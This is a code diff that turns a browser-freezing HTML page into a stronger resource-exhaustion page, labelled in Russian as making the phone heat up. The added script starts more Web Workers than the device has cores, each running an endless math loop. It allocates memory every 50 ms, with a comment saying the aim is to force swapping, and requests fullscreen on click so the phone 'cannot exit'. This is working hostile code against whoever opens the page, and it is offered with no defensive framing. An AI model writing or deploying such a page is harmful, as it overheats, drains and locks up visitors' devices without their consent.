@@ -2,30 +2,44 @@
 <html>
 <head>
     <meta charset="utf-8">
-    <title>System Halt</title>
+    <title>Max Load</title>
 </head>
-<body style="font-family: sans-serif; text-align: center; padding-top: 50px; background: #000; color: #fff;">
-    <h3>ТЕЛЕФОН ЗАВИС...</h3>
-    <div id="out" style="font-size: 40px; color: red;">0</div>
+<body style="font-family: sans-serif; text-align: center; padding-top: 50px; background: #000; color: #fff; margin: 0;">
+    <h3>ТЕЛЕФОН ГРЕЕТСЯ...</h3>
+    <div id="out" style="font-size: 30px; color: red;">Ожидание...</div>
     <script>
-        let count = 0;
-        const out = document.getElementById('out');
-
-        // Основной поток, который полностью блокирует браузер
-        function hardBlock() {
+        // 1. Запускаем фоновые потоки (жрут процессор)
+        const workerCode = `
+            let count = 0;
             while(true) {
-                // Огромное количество математики
-                for(let i = 0; i < 1000000; i++) {
-                    count += Math.sqrt(i) * Math.sin(i);
-                }
-                // Обновляем счетчик, но браузер не сможет даже перерисовать экран,
-                // пока не выйдет из этого цикла (а он не выйдет)
-                out.textContent = count;
+                for(let i=0; i<1000000; i++) { count += Math.sqrt(i) * Math.sin(i); }
             }
+        `;
+        const blob = new Blob([workerCode], { type: 'application/javascript' });
+        const workerUrl = URL.createObjectURL(blob);
+        
+        let numWorkers = (navigator.hardwareConcurrency || 4) + 4;
+        for (let i = 0; i < numWorkers; i++) {
+            new Worker(workerUrl);
         }
 
-        // Запускаем блокировку
-        hardBlock();
+        // 2. Забиваем память (чтобы вызвать свопинг)
+        let memory = [];
+        let memCount = 0;
+        setInterval(() => {
+            try {
+                memory.push(new Array(500000).fill(Math.random()));
+                memCount += 5;
+                document.getElementById('out').textContent = 'Потоков: ' + numWorkers + ' | ОЗУ: ' + memCount + ' МБ';
+            } catch(e) {}
+        }, 50);
+
+        // 3. Пытаемся включить полноэкранный режим (чтобы телефон не мог выйти)
+        document.body.addEventListener('click', () => {
+            if (document.body.requestFullscreen) {
+                document.body.requestFullscreen();
+            }
+        });
     </script>
 </body>
 </html>
